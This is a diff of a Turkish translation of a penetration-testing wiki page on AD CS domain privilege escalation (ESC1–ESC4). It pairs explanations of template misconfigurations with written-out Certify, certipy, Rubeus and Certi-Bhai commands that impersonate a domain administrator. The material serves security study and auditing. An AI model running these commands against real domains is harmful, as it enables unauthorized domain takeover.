@@ -1,39 +1,39 @@
-# AD CS Etki Alanı Yetki Yükseltme
+# <span class="translation-source-anchor" id="ad-cs-domain-escalation"></span>AD CS Etki Alanı Yetki Yükseltme
 
 {{#include ../../../banners/hacktricks-training.md}}
 
 
-**Bu, aşağıdaki yazılardaki yetki yükseltme tekniği bölümlerinin özetidir:**
+**Bu, gönderilerin yetki yükseltme tekniği bölümlerinin bir özetidir:**
 
 - [https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf](https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf)<sup>[[6]](#references)</sup>
 - [https://research.ifcr.dk/certipy-4-0-esc9-esc10-bloodhound-gui-new-authentication-and-request-methods-and-more-7237d88061f7](https://research.ifcr.dk/certipy-4-0-esc9-esc10-bloodhound-gui-new-authentication-and-request-methods-and-more-7237d88061f7)<sup>[[7]](#references)</sup>
 - [https://github.com/ly4k/Certipy](https://github.com/ly4k/Certipy)
 
-## Yanlış Yapılandırılmış Sertifika Şablonları - ESC1
+## <span class="translation-source-anchor" id="misconfigured-certificate-templates---esc1"></span>Hatalı Yapılandırılmış Sertifika Şablonları - ESC1
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation"></span>Açıklama
 
-### Yanlış Yapılandırılmış Sertifika Şablonları - ESC1 Açıklaması
+### <span class="translation-source-anchor" id="misconfigured-certificate-templates---esc1-explained"></span>Hatalı Yapılandırılmış Sertifika Şablonları - ESC1 Açıklaması
 
 - **Kurumsal CA, düşük ayrıcalıklı kullanıcılara kayıt hakları verir.**
 - **Yönetici onayı gerekmez.**
 - **Yetkili personelin imzaları gerekmez.**
-- **Sertifika şablonlarındaki güvenlik tanımlayıcıları aşırı izin vericidir ve düşük ayrıcalıklı kullanıcıların kayıt hakkı elde etmesine olanak tanır.**
+- **Sertifika şablonlarındaki güvenlik tanımlayıcıları aşırı izin verici yapılandırılmıştır ve düşük ayrıcalıklı kullanıcıların kayıt hakkı elde etmesine olanak tanır.**
 - **Sertifika şablonları, kimlik doğrulamayı kolaylaştıran EKU'ları tanımlayacak şekilde yapılandırılmıştır:**
-  - İstemci Kimlik Doğrulaması (OID 1.3.6.1.5.5.7.3.2), PKINIT İstemci Kimlik Doğrulaması (1.3.6.1.5.2.3.4), Akıllı Kart Oturumu Açma (OID 1.3.6.1.4.1.311.20.2.2), Herhangi Bir Amaç (OID 2.5.29.37.0) gibi Genişletilmiş Anahtar Kullanımı (EKU) tanımlayıcıları veya EKU bulunmaması (SubCA) yer alır.
+  - İstemci Kimlik Doğrulaması (OID 1.3.6.1.5.5.7.3.2), PKINIT İstemci Kimlik Doğrulaması (1.3.6.1.5.2.3.4), Akıllı Kart Oturumu Açma (OID 1.3.6.1.4.1.311.20.2.2), Herhangi Bir Amaç (OID 2.5.29.37.0) gibi Genişletilmiş Anahtar Kullanımı (EKU) tanımlayıcıları veya EKU bulunmaması (SubCA) bu kapsamdadır.
 - **Şablon, istekte bulunanların Sertifika İmzalama İsteğine (CSR) bir subjectAltName eklemesine izin verir:**
-  - Active Directory (AD), kimlik doğrulaması için sertifikadaki subjectAltName'e (SAN) öncelik verir. Bu nedenle, CSR'de SAN belirtilerek herhangi bir kullanıcıyı (ör. etki alanı yöneticisini) taklit etmek üzere sertifika istenebilir. İstekte bulunanın SAN belirtip belirtemeyeceği, sertifika şablonunun AD nesnesindeki `mspki-certificate-name-flag` özelliğiyle belirlenir. Bu özellik bir bit maskesidir ve `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` bayrağının bulunması, istekte bulunanın SAN belirtmesine izin verir.
+  - Active Directory (AD), mevcutsa kimlik doğrulaması için sertifikadaki subjectAltName'i (SAN) önceliklendirir. Bu, CSR'de SAN belirtilerek herhangi bir kullanıcının (ör. etki alanı yöneticisinin) kimliğine bürünmek üzere sertifika istenebileceği anlamına gelir. SAN'ın istekte bulunan tarafından belirtilip belirtilemeyeceği, sertifika şablonunun AD nesnesindeki `mspki-certificate-name-flag` özelliğiyle gösterilir. Bu özellik bir bit maskesidir; `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` bayrağının bulunması, istekte bulunanın SAN belirtmesine izin verir.
 
 > [!CAUTION]
-> Bu ayarlar, ESC1 şablonu adayı olduğunu gösterir; tamamlanmış bir taklit yolunu değil. Hedef sorumlunun şablonu yayımlayan bir CA üzerinden kayıt yaptırabildiğini, CA kaydına izin verildiğini ve verilen sertifikanın kimlik doğrulama uç noktasının güçlü SID eşleme kurallarını karşıladığını doğrulayın. Güncel yamalı KDC'ler, sertifikadaki SID hedefle eşleşmediğinde istenen UPN'yi reddedebilir; bkz. [Microsoft'un sertifika eşleme kılavuzu](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers).
+> Bu ayarlar, tamamlanmış bir kimliğe bürünme yolunu değil, ESC1 şablonu adayını belirler. Hedef sorumlunun şablonu yayımlayan bir CA'da kayıt yaptırabildiğini, CA kaydına izin verildiğini ve verilen sertifikanın kimlik doğrulama uç noktasının güçlü SID eşleme kurallarını karşıladığını kontrol edin. Güncel yamalara sahip KDC'ler, sertifikanın SID'si hedefle eşleşmiyorsa istenen UPN'yi reddedebilir; bkz. [Microsoft'un sertifika eşleme kılavuzu](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers).
 
-**Etki Alanı Bilgisayarları** grubuna verilen kayıt hakları, özgün kullanıcı kayıt yaptıramasa bile hazırlanan bir bilgisayar kimliğinin uygun olmasını sağlayabilir. Bilgisayar sorumlusunun haklarını ayrıca değerlendirin. İstek oluşturmadan önce `msPKI-Minimal-Key-Size` değerini kontrol edin: 4096 bit RSA anahtarı gerektiren bir şablon, istemcinin varsayılan 2048 bit anahtarını reddeder. İstekte sağlanan bir hedef SID, SID uyuşmazlığını yalnızca CA ve KDC ortaya çıkan sertifikayı ve eşlemeyi kabul ediyorsa giderebilir; şablon bayrakları veya tek başına bir Enroll ACE bunun kanıtı değildir.
+**Etki Alanı Bilgisayarları** grubuna verilen kayıt hakları, asıl kullanıcı kayıt yaptıramasa bile hazırlık aşamasındaki bir bilgisayar kimliğini uygun hâle getirebilir. Bilgisayar sorumlusunun haklarını ayrıca değerlendirin. İstek göndermeden önce `msPKI-Minimal-Key-Size` değerini kontrol edin: 4096 bit RSA anahtarı gerektiren bir şablon, istemcinin varsayılan 2048 bit anahtarını reddeder. İstekte belirtilen bir hedef SID, SID uyuşmazlığını ancak CA ve KDC ortaya çıkan sertifikayı ve eşlemeyi kabul ederse giderebilir; ne şablon bayrakları ne de tek başına bir Enroll ACE bunu kanıtlar.
 
-Bu özellik bazen ürünlerin veya dağıtım hizmetlerinin HTTPS ya da ana makine sertifikalarını anında oluşturmasını desteklemek için veya yeterli bilgi sahibi olunmadığından etkinleştirilir.
+Bu özellik bazen ürünlerin veya dağıtım hizmetlerinin anında HTTPS ya da ana bilgisayar sertifikaları oluşturmasını desteklemek için veya konuya dair bilgi eksikliği nedeniyle etkinleştirilir.
 
-Bu seçeneğin kullanıldığı bir sertifika oluşturmanın uyarı verdiği belirtilmiştir. Ancak mevcut bir sertifika şablonu (örneğin `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` etkin olan `WebServer` şablonu) çoğaltılıp kimlik doğrulama OID'si içerecek şekilde değiştirildiğinde uyarı gösterilmez.<sup>[[6]](#references)</sup>
+Bu seçeneğin kullanılmasıyla sertifika oluşturmanın bir uyarıyı tetiklediği belirtiliyor; mevcut bir sertifika şablonu (örneğin `WebServer` şablonu, `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` etkin olan) kopyalanıp kimlik doğrulama OID'si eklenecek şekilde değiştirildiğinde ise böyle bir durum söz konusu değildir.<sup>[[6]](#references)</sup>
 
-### Kötüye Kullanım
+### <span class="translation-source-anchor" id="abuse"></span>Kötüye Kullanım
 
 **Güvenlik açığı bulunan sertifika şablonlarını bulmak** için şunu çalıştırabilirsiniz:
 
@@ -42,7 +42,7 @@ Certify.exe find /vulnerable
 certipy find -username john@corp.local -password Passw0rd -dc-ip 172.16.126.128
 ```
 
-Bu güvenlik açığını **bir yöneticiyi taklit etmek için kötüye kullanmak** amacıyla şu komut çalıştırılabilir:
+**Bu güvenlik açığını kötüye kullanarak yönetici kimliğine bürünmek** için şu komut çalıştırılabilir:
 
 ```bash
 # Impersonate by setting SAN to a target principal (UPN or sAMAccountName)
@@ -60,74 +60,74 @@ certipy req -username john@corp.local -password Passw0rd! -target-ip ca.corp.loc
   -template 'ESC1' -upn 'administrator@corp.local'
 ```
 
-Ardından oluşturulan **sertifikayı `.pfx`** biçimine dönüştürebilir ve bunu **Rubeus veya certipy kullanarak yeniden kimlik doğrulaması yapmak** için kullanabilirsiniz:<sup>[[5]](#references)</sup>
+Ardından oluşturulan **sertifikayı `.pfx`** biçimine dönüştürebilir ve **Rubeus veya certipy kullanarak yeniden kimlik doğrulaması yapmak** için kullanabilirsiniz:<sup>[[5]](#references)</sup>
 
 ```bash
 Rubeus.exe asktgt /user:localdomain /certificate:localadmin.pfx /password:password123! /ptt
 certipy auth -pfx 'administrator.pfx' -username 'administrator' -domain 'corp.local' -dc-ip 172.16.19.100
 ```
 
-Windows ikili dosyaları "Certreq.exe" ve "Certutil.exe", PFX oluşturmak için kullanılabilir: https://gist.github.com/b4cktr4ck2/95a9b908e57460d9958e8238f85ef8ee
+PFX oluşturmak için Windows ikili dosyaları "Certreq.exe" ve "Certutil.exe" kullanılabilir: https://gist.github.com/b4cktr4ck2/95a9b908e57460d9958e8238f85ef8ee
 
-AD Forest’ün yapılandırma şemasındaki sertifika şablonları; özellikle onay veya imza gerektirmeyen, Client Authentication ya da Smart Card Logon EKU’suna sahip ve `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` bayrağı etkin olan şablonlar, aşağıdaki LDAP sorgusu çalıştırılarak listelenebilir:
+AD Ormanı'nın yapılandırma şemasındaki sertifika şablonlarını; özellikle onay veya imza gerektirmeyen, İstemci Kimlik Doğrulaması ya da Akıllı Kart Oturumu Açma EKU'suna sahip olan ve `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` bayrağı etkin olanları, aşağıdaki LDAP sorgusunu çalıştırarak sıralayabilirsiniz:
 
 ```
 (&(objectclass=pkicertificatetemplate)(!(mspki-enrollmentflag:1.2.840.113556.1.4.804:=2))(|(mspki-ra-signature=0)(!(mspki-rasignature=*)))(|(pkiextendedkeyusage=1.3.6.1.4.1.311.20.2.2)(pkiextendedkeyusage=1.3.6.1.5.5.7.3.2)(pkiextendedkeyusage=1.3.6.1.5.2.3.4)(pkiextendedkeyusage=2.5.29.37.0)(!(pkiextendedkeyusage=*)))(mspkicertificate-name-flag:1.2.840.113556.1.4.804:=1))
 ```
 
-## Yanlış Yapılandırılmış Sertifika Şablonları - ESC2
+## <span class="translation-source-anchor" id="misconfigured-certificate-templates---esc2"></span>Yanlış Yapılandırılmış Sertifika Şablonları - ESC2
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-1"></span>Açıklama
 
 İkinci kötüye kullanım senaryosu, ilk senaryonun bir çeşididir:
 
-1. Enterprise CA tarafından düşük ayrıcalıklı kullanıcılara kayıt hakları verilir.
-2. Yönetici onayı gereksinimi devre dışı bırakılır.
-3. Yetkili imza gereksinimi kaldırılır.
+1. Kurumsal CA, düşük ayrıcalıklı kullanıcılara kayıt hakları verir.
+2. Yönetici onayı gereksinimi devre dışı bırakılmıştır.
+3. Yetkili imza gereksinimi kaldırılmıştır.
 4. Sertifika şablonundaki aşırı izin verici bir güvenlik tanımlayıcısı, düşük ayrıcalıklı kullanıcılara sertifika kaydı hakları verir.
-5. **Sertifika şablonu, Any Purpose EKU'yu veya hiç EKU içermeyecek şekilde tanımlanmıştır.**
+5. **Sertifika şablonu, Any Purpose EKU'yu veya hiç EKU olmamasını içerecek şekilde tanımlanmıştır.**
 
-**Any Purpose EKU**, saldırganın istemci kimlik doğrulama, sunucu kimlik doğrulama, kod imzalama vb. **herhangi bir amaçla** kullanılabilecek bir sertifika edinmesine olanak tanır. Bu senaryoyu istismar etmek için **ESC3 için kullanılan tekniğin** aynısı kullanılabilir.
+**Any Purpose EKU** , saldırganın istemci kimlik doğrulaması, sunucu kimlik doğrulaması, kod imzalama vb. **herhangi bir amaç** için sertifika edinmesine olanak tanır. Bu senaryodan yararlanmak için **ESC3'te kullanılan teknik** uygulanabilir.
 
-Alt CA sertifikaları gibi davranan **EKU içermeyen** sertifikalar **herhangi bir amaçla** istismar edilebilir ve **yeni sertifikaları imzalamak için de kullanılabilir**. Bu nedenle saldırgan, bir alt CA sertifikasından yararlanarak yeni sertifikalarda rastgele EKU'lar veya alanlar belirtebilir.
+**EKU'su olmayan** ve alt CA sertifikası işlevi gören sertifikalar **herhangi bir amaçla** kullanılabilir ve **yeni sertifikaları imzalamak için de kullanılabilir**. Bu nedenle saldırgan, bir alt CA sertifikasından yararlanarak yeni sertifikalarda istediği EKU'ları veya alanları belirtebilir.
 
-Ancak, alt CA **`NTAuthCertificates`** nesnesi tarafından güvenilir değilse (varsayılan ayar budur), **etki alanı kimlik doğrulaması** için oluşturulan yeni sertifikalar çalışmaz. Buna rağmen saldırgan, **herhangi bir EKU** ve rastgele sertifika değerleri içeren **yeni sertifikalar** oluşturabilir. Bunlar çok çeşitli amaçlar için (ör. kod imzalama, sunucu kimlik doğrulama vb.) **kötüye kullanılabilir** ve ağdaki SAML, AD FS veya IPSec gibi diğer uygulamalar açısından önemli sonuçlar doğurabilir.<sup>[[6]](#references)</sup>
+Ancak alt CA'ya **`NTAuthCertificates`** nesnesi tarafından güvenilmiyorsa (varsayılan ayar budur), **etki alanı kimlik doğrulaması** için oluşturulan yeni sertifikalar çalışmaz. Bununla birlikte saldırgan, herhangi bir EKU'ya ve istenen sertifika değerlerine sahip **yeni sertifikalar** oluşturabilir. Bunlar çok çeşitli amaçlar için **kötüye kullanılabilir** (ör. kod imzalama, sunucu kimlik doğrulaması vb.) ve ağdaki SAML, AD FS veya IPSec gibi diğer uygulamalar üzerinde önemli sonuçlar doğurabilir.<sup>[[6]](#references)</sup>
 
-AD Forest yapılandırma şemasında bu senaryoyla eşleşen şablonları numaralandırmak için aşağıdaki LDAP sorgusu çalıştırılabilir:
+AD Ormanı'nın yapılandırma şemasında bu senaryoya uyan şablonları sıralamak için aşağıdaki LDAP sorgusu çalıştırılabilir:
 
 ```
 (&(objectclass=pkicertificatetemplate)(!(mspki-enrollmentflag:1.2.840.113556.1.4.804:=2))(|(mspki-ra-signature=0)(!(mspki-rasignature=*)))(|(pkiextendedkeyusage=2.5.29.37.0)(!(pkiextendedkeyusage=*))))
 ```
 
-## Yanlış Yapılandırılmış Enrollment Agent Şablonları - ESC3
+## <span class="translation-source-anchor" id="misconfigured-enrolment-agent-templates---esc3"></span>Yanlış Yapılandırılmış Kayıt Aracısı Şablonları - ESC3
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-2"></span>Açıklama
 
-Bu senaryo birinci ve ikinci senaryolara benzer, ancak **farklı bir EKU'nun** (Certificate Request Agent) ve **2 farklı şablonun** kötüye kullanılmasını içerir (bu nedenle 2 ayrı gereksinim kümesi vardır).
+Bu senaryo ilk ve ikinciye benzer, ancak **farklı bir EKU'yu** (Sertifika İstek Aracısı) ve **2 farklı şablonu** **kötüye kullanır** (dolayısıyla 2 gereksinim kümesi vardır),
 
-Microsoft belgelerinde **Enrollment Agent** olarak bilinen **Certificate Request Agent EKU'su** (OID 1.3.6.1.4.1.311.20.2.1), bir sorumlunun başka bir kullanıcı **adına bir sertifika için kayıt olmasına** olanak tanır.
+Microsoft belgelerinde **Kayıt Aracısı** olarak bilinen **Sertifika İstek Aracısı EKU'su** (OID 1.3.6.1.4.1.311.20.2.1), bir sorumlunun başka bir kullanıcının **adına** **sertifika** **almasını** sağlar.
 
-**“Enrollment agent”**, böyle bir **şablon** için kayıt olur ve elde ettiği **sertifikayı, diğer kullanıcı adına CSR'yi birlikte imzalamak için kullanır**. Ardından **birlikte imzalanmış CSR'yi**, **“başkası adına kayıt olmayı” sağlayan** bir **şablona** kayıt olmak üzere CA'ya **gönderir** ve CA, **“diğer” kullanıcıya ait bir sertifikayla** yanıt verir.<sup>[[6]](#references)</sup>
+**“Kayıt aracısı”** böyle bir **şablona** kaydolur ve elde ettiği **sertifikayı, diğer kullanıcı adına bir CSR'yi birlikte imzalamak için kullanır**. Ardından **birlikte imzalanmış CSR'yi** CA'ya **gönderir** ve **“başkası adına kayıt olma”ya izin veren** bir **şablona** kaydolur, CA da **“diğer” kullanıcıya ait bir sertifika** ile yanıt verir.<sup>[[6]](#references)</sup>
 
-**Gereksinimler 1:**
+**1. gereksinimler:**
 
-- Enterprise CA, düşük ayrıcalıklı kullanıcılara kayıt hakları verir.
-- Yönetici onayı gereksinimi devre dışıdır.
+- Kurumsal CA, düşük ayrıcalıklı kullanıcılara kayıt hakları verir.
+- Yönetici onayı gereksinimi kaldırılmıştır.
 - Yetkili imza gereksinimi yoktur.
 - Sertifika şablonunun güvenlik tanımlayıcısı aşırı izin vericidir ve düşük ayrıcalıklı kullanıcılara kayıt hakları verir.
-- Sertifika şablonu, diğer sorumlular adına başka sertifika şablonları için istekte bulunmayı sağlayan Certificate Request Agent EKU'sunu içerir.
+- Sertifika şablonu, diğer sorumlular adına başka sertifika şablonları için istekte bulunulmasını sağlayan Sertifika İstek Aracısı EKU'sunu içerir.
 
-**Gereksinimler 2:**
+**2. gereksinimler:**
 
-- Enterprise CA, düşük ayrıcalıklı kullanıcılara kayıt hakları verir.
+- Kurumsal CA, düşük ayrıcalıklı kullanıcılara kayıt hakları verir.
 - Yönetici onayı atlanır.
-- Sürüm 1 hedef şablon, yeni ayrıntılı yayımlama ilkesi denetimleri olmadan bir enrollment agent'ı kabul edebilir; sürüm 2 veya daha yeni şablonlarda, şablonu yalnızca sürümüne bakarak elemek yerine uygulama ilkesi yayımlama gereksinimlerini ve yetkili imzaları değerlendirin.
+- Sürüm 1 hedef şablonu, daha yeni ayrıntılı yayın ilkesi denetimleri olmadan bir kayıt aracısını kabul edebilir; sürüm 2 veya daha yenisi için şablonu yalnızca sürümüne bakarak elemek yerine uygulama ilkesi yayın gereksinimlerini ve yetkili imzaları değerlendirin.
 - Sertifika şablonunda tanımlı bir EKU, etki alanı kimlik doğrulamasına izin verir.
-- CA'da enrollment agent kısıtlamaları uygulanmaz.
+- Kayıt aracılarına yönelik kısıtlamalar CA'de uygulanmaz.
 
-Hedef şablon ayrıca seçilen CA tarafından yayımlanmalı, hedef hesabın kayıt olmasına izin vermeli ve amaçlanan etki alanı kimlik doğrulama kullanımını desteklemelidir. Bu hesaptaki gerekli konu/SAN özniteliklerini kontrol edin; örneğin, AD'den konu e-postası oluşturan bir şablon, gerekli `mail` değeri olmayan bir hesap için sertifika veremez. Tek başına bir agent sertifikası, bu hedef şablon gereksinimlerini karşılamaz.
+Hedef şablon ayrıca seçilen CA tarafından yayımlanmış olmalı, hedef hesabın kayıt olmasına izin vermeli ve amaçlanan etki alanı kimlik doğrulama kullanımını desteklemelidir. Bu hesapta gerekli konu/SAN özniteliklerini kontrol edin; örneğin AD'den konu e-postası oluşturan bir şablon, gerekli `mail` değeri olmayan bir hesap için sertifika veremez. Yalnızca bir aracı sertifikasına sahip olmak, bu hedef şablon koşullarını karşılamaz.
 
-### Kötüye Kullanım
+### <span class="translation-source-anchor" id="abuse-1"></span>Kötüye Kullanım
 
 Bu senaryoyu kötüye kullanmak için [**Certify**](https://github.com/GhostPack/Certify) veya [**Certipy**](https://github.com/ly4k/Certipy) kullanabilirsiniz:<sup>[[4]](#references)</sup>
 
@@ -145,13 +145,13 @@ certipy req -username john@corp.local -password Pass0rd! -target-ip ca.corp.loca
 Rubeu.exe asktgt /user:CORP\itadmin /certificate:itadminenrollment.pfx /password:asdf
 ```
 
-**Enrollment agent certificate** edinmesine izin verilen **kullanıcılar**, enrollment **agent**'larının enrollment yapmasına izin verilen şablonlar ve enrollment agent'ın adına işlem yapabileceği **hesaplar**, kurumsal CA'lar tarafından kısıtlanabilir. Bunun için `certsrc.msc` **snap-in**'i açılır, **CA'ya sağ tıklanır**, **Properties** seçilir ve ardından “Enrollment Agents” sekmesine **gidilir**.
+Kurumsal CA'ler, **kayıt aracısı sertifikası** **edinebilen** **kullanıcıları** , **aracıların** kayıt olmasına izin verilen şablonları ve kayıt aracısının adına hareket edebileceği **hesapları** kısıtlayabilir. Bu, `certsrc.msc` **eklentisinin** açılması, **CA'ya sağ tıklanması**, **Özellikler'e tıklanması** ve ardından “Enrollment Agents” sekmesine **gidilmesiyle** gerçekleştirilir.
 
-Ancak CA'lar için **varsayılan** ayarın “**Do not restrict enrollment agents**” olduğu belirtilmektedir. Yöneticiler enrollment agent'ları kısıtlamayı etkinleştirip “Restrict enrollment agents” ayarını seçtiğinde bile varsayılan yapılandırma son derece izin vericidir. **Everyone** grubuna tüm şablonlarda herhangi biri olarak enrollment yapma izni verir.
+Ancak CA'lar için **varsayılan** ayarın “**Kayıt aracılarını kısıtlama**” olduğu belirtilmektedir. Yöneticiler kayıt aracılarına yönelik kısıtlamayı etkinleştirip “Kayıt aracılarını kısıtla” olarak ayarladığında bile, varsayılan yapılandırma son derece izin verici kalır. **Everyone** grubunun, herhangi biri olarak tüm şablonlara kayıt olmasına izin verir.
 
-### Certi-Bhai ile yalnızca Windows'ta çalışan PowerShell PoC'leri
+### <span class="translation-source-anchor" id="windows-only-powershell-pocs-with-certi-bhai"></span>Certi-Bhai ile yalnızca Windows'ta çalışan PowerShell PoC'leri
 
-[**Certi-Bhai**](https://github.com/incredibleindishell/Certi-Bhai), Certify veya Certipy kullanmadan ESC1 ve ESC2/ESC3'ü gerçekleştirir. Betikleri, `X509Enrollment` COM API'siyle dışa aktarılabilir 2048 bitlik bir RSA anahtarı oluşturur, bir PKCS#10 isteği hazırlar, LDAP üzerinden ilk `pKIEnrollmentService` nesnesini bulur, isteği `CertificateAuthority.Request` aracılığıyla gönderir, yanıtı `Cert:\CurrentUser\My` konumuna yükler ve Base64 kodlu bir PFX dışa aktarır. ESC1 betiği, saldırganın seçtiği bir UPN SAN'ı (`XCN_CERT_ALT_NAME_USER_PRINCIPLE_NAME`, değer `0xb`) eklerken ESC2/ESC3 betikleri, ilk sertifikayı kullanarak başkası adına bir PKCS#7 isteği imzalar.<sup>[[27]](#references)</sup>
+[**Certi-Bhai**](https://github.com/incredibleindishell/Certi-Bhai), Certify veya Certipy olmadan ESC1 ve ESC2/ESC3'ü uygulamaya koyar. Betikleri, `X509Enrollment` COM API'siyle dışa aktarılabilir 2048 bitlik bir RSA anahtarı oluşturur, PKCS#10 isteği hazırlar, LDAP üzerinden ilk `pKIEnrollmentService`'i bulur ve isteği `CertificateAuthority.Request` üzerinden gönderir, yanıtı `Cert:\CurrentUser\My` konumuna yükler ve Base64 kodlu bir PFX dışa aktarır. ESC1 betiği, saldırganın seçtiği bir UPN SAN'ı ekler (`XCN_CERT_ALT_NAME_USER_PRINCIPLE_NAME`, değer `0xb`); ESC2/ESC3 betikleri ise ilk sertifikayı, başka biri adına bir PKCS#7 isteğini imzalamak için kullanır.<sup>[[27]](#references)</sup>
 
 ```powershell
 # ESC1: supply the identity in the subject and UPN SAN
@@ -163,54 +163,54 @@ Ancak CA'lar için **varsayılan** ayarın “**Do not restrict enrollment agent
   -target_user "administrator" -domain "CORP" -pfxPass "PfxPass!"
 ```
 
-Betikler, Rubeus ile doğrudan kullanmak üzere özel anahtarı içeren **PFX**'in Base64 kodlamasını yazdırır. Bunu `[Convert]::ToBase64String($cert.RawData)` ile değiştirmeyin: `RawData` yalnızca açık sertifikayı kodlar ve PKINIT isteğini imzalayamaz.<sup>[[5]](#references)[[27]](#references)</sup>
+Betikler, Rubeus ile doğrudan kullanıma yönelik özel anahtarı da içeren **PFX**'in Base64 kodlamasını yazdırır. Bunu `[Convert]::ToBase64String($cert.RawData)` ile değiştirmeyin: `RawData` yalnızca genel sertifikayı kodlar ve PKINIT isteğini imzalayamaz.<sup>[[5]](#references)[[27]](#references)</sup>
 
 ```powershell
 Rubeus.exe asktgt /user:administrator /certificate:<BASE64_PFX> /password:PfxPass! /nowrap
 ```
 
-## Güvenlik Açığı Bulunan Sertifika Şablonu Erişim Denetimi - ESC4
+## <span class="translation-source-anchor" id="vulnerable-certificate-template-access-control---esc4"></span>Güvenlik Açığı Bulunan Sertifika Şablonu Erişim Denetimi - ESC4
 
-### **Açıklama**
+### <span class="translation-source-anchor" id="explanation-3"></span>**Açıklama**
 
-**Sertifika şablonları** üzerindeki **güvenlik tanımlayıcısı**, **AD sorumlularının** şablonla ilgili sahip olduğu **izinleri** tanımlar.
+**Sertifika şablonları** üzerindeki **güvenlik tanımlayıcısı** , belirli **AD sorumlularının** şablon üzerindeki **izinlerini** tanımlar.
 
-Bir **saldırgan**, bir **şablonu** **değiştirmek** ve **önceki bölümlerde** açıklanan **istismar edilebilir yanlış yapılandırmaları** uygulamak için gerekli **izinlere** sahipse, ayrıcalık yükseltme mümkün olabilir.
+Bir **saldırgan** , bir **şablonu** **değiştirmek** ve **istismar edilebilir yanlış yapılandırmalardan** herhangi birini **oluşturmak** için gerekli **izinlere** sahipse, bunlar **önceki bölümlerde** açıklanmıştır; bu da ayrıcalık yükseltmeyi mümkün kılabilir.
 
 Sertifika şablonları için geçerli olan önemli izinler şunlardır:<sup>[[6]](#references)</sup>
 
-- **Owner:** Nesne üzerinde örtük denetim sağlar ve tüm özniteliklerin değiştirilmesine olanak tanır.
-- **FullControl:** Tüm öznitelikleri değiştirme yeteneği de dahil olmak üzere nesne üzerinde tam yetki sağlar.
-- **WriteOwner:** Nesnenin sahibinin, saldırganın denetimindeki bir sorumlu olarak değiştirilmesine izin verir.
-- **WriteDacl:** Erişim denetimlerinin değiştirilmesine olanak tanır ve saldırgana FullControl izni verilmesini sağlayabilir.
-- **WriteProperty:** Nesne özelliklerinin düzenlenmesine izin verir.
+- **Owner:** Nesne üzerinde örtük denetim yetkisi verir ve tüm özniteliklerin değiştirilmesine olanak tanır.
+- **FullControl:** Tüm öznitelikleri değiştirme olanağı da dahil olmak üzere nesne üzerinde tam yetki sağlar.
+- **WriteOwner:** Nesnenin sahibini, saldırganın denetimindeki bir sorumlu olarak değiştirmeye izin verir.
+- **WriteDacl:** Erişim denetimlerinin değiştirilmesine olanak tanır ve saldırgana FullControl verilmesini sağlayabilir.
+- **WriteProperty:** Nesnenin tüm özelliklerinin düzenlenmesine izin verir.
 
-`CN=Certificate Templates,CN=Public Key Services,CN=Services,...` kapsayıcısındaki DACL'yi de inceleyin. [`pKICertificateTemplate` sınıfına](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adsc/db4b45f7-e57a-4ae1-9b8f-1b107b69d98c) kapsamlandırılmış geçerli bir `CreateChild` ACE'si veya geniş kapsamlı tam denetim, yeni bir şablon nesnesi oluşturmak için kullanılabilir. [Microsoft'un belgelerine](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-wcce/9279abb2-3dfa-4631-845c-43c187ac4b44) göre bu kapsayıcı, söz konusu şablon nesnelerini barındırır. Oluşturma işleminin mümkün olup olmadığına karar vermeden önce eşleşen deny ACE'lerini ve devralma ayarlarını inceleyin. Oluşturulan bir şablon tek başına sertifika vermez: Bir CA'nın şablonu yayımlaması, istekte bulunan sorumlunun enrollment erişimine sahip olması ve sertifikanın kimlik doğrulama uç noktasında hedeflenen kimlikle eşleşmesi gerekir.
+Ayrıca `CN=Certificate Templates,CN=Public Key Services,CN=Services,...` kapsayıcısındaki DACL'yi inceleyin. [`pKICertificateTemplate` sınıfıyla](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adsc/db4b45f7-e57a-4ae1-9b8f-1b107b69d98c) sınırlandırılmış, uygun bir `CreateChild` ACE veya geniş kapsamlı tam denetim, yeni bir şablon nesnesi oluşturmak için aday bir izindir. [Microsoft'un belgelerinde](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-wcce/9279abb2-3dfa-4631-845c-43c187ac4b44) bu kapsayıcının söz konusu şablon nesnelerini barındırdığı belirtilir. Oluşturma işleminin mümkün olup olmadığına karar vermeden önce eşleşen deny ACE'leri ve devralma ayarlarını inceleyin. Oluşturulan bir şablon tek başına sertifika vermez: bir CA şablonu yayımlamalı, istekte bulunan sorumlu hesabın kayıt erişimi olmalı ve sertifika, kimlik doğrulama uç noktasında hedeflenen kimlikle eşleşmelidir.
 
-### Kötüye Kullanım
+### <span class="translation-source-anchor" id="abuse-2"></span>Kötüye Kullanım
 
-Şablonlar ve diğer PKI nesneleri üzerinde düzenleme haklarına sahip sorumluları belirlemek için Certify ile numaralandırma yapın:
+Şablonlar ve diğer PKI nesneleri üzerinde düzenleme hakları olan sorumlu hesapları belirlemek için Certify ile numaralandırma yapın:
 
 ```bash
 Certify.exe find /showAllPermissions
 Certify.exe pkiobjects /domain:corp.local /showAdmins
 ```
 
-Önceki örneğe benzer bir privesc örneği:
+Önceki örneğe benzer bir ayrıcalık yükseltme örneği:
 
 <figure><img src="../../../images/image (814).png" alt=""><figcaption></figcaption></figure>
 
-ESC4, bir kullanıcının sertifika şablonu üzerinde yazma ayrıcalıklarına sahip olmasıdır. Örneğin bu durum, sertifika şablonunun yapılandırmasını ESC1'e karşı savunmasız hâle getirecek şekilde değiştirmek için kötüye kullanılabilir.
